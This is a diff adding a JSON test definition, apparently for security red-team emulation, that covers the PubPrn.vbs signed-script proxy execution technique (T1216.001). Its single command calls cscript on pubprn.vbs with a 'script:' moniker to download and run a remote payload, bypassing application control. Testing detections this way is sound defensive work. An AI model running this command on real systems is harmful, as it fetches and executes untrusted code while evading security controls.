@@ -1,0 +1,13 @@
+{
+  "ID": "T1216.001",
+  "Title": "Signed Script Proxy Execution: Pubprn",
+  "Description": "This technique abuses the signed Microsoft PubPrn.vbs script to proxy execution of attacker-supplied scripts or payloads, bypassing application control protections that trust signed scripts.",
+  "atomic_tests": [
+    {
+      "title": "PubPrn.vbs Signed Script Bypass",
+      "auto_generated_guid": "9dd29a1f-1e16-4862-be83-913b10a88f6c",
+      "description": "Executes the signed PubPrn.vbs script with options to download and execute an arbitrary payload.",
+      "command": "cscript.exe /b C:\\Windows\\System32\\Printing_Admin_Scripts\\en-US\\pubprn.vbs localhost \"script:#{remote_payload}\"\n"
+    }
+  ]
+}
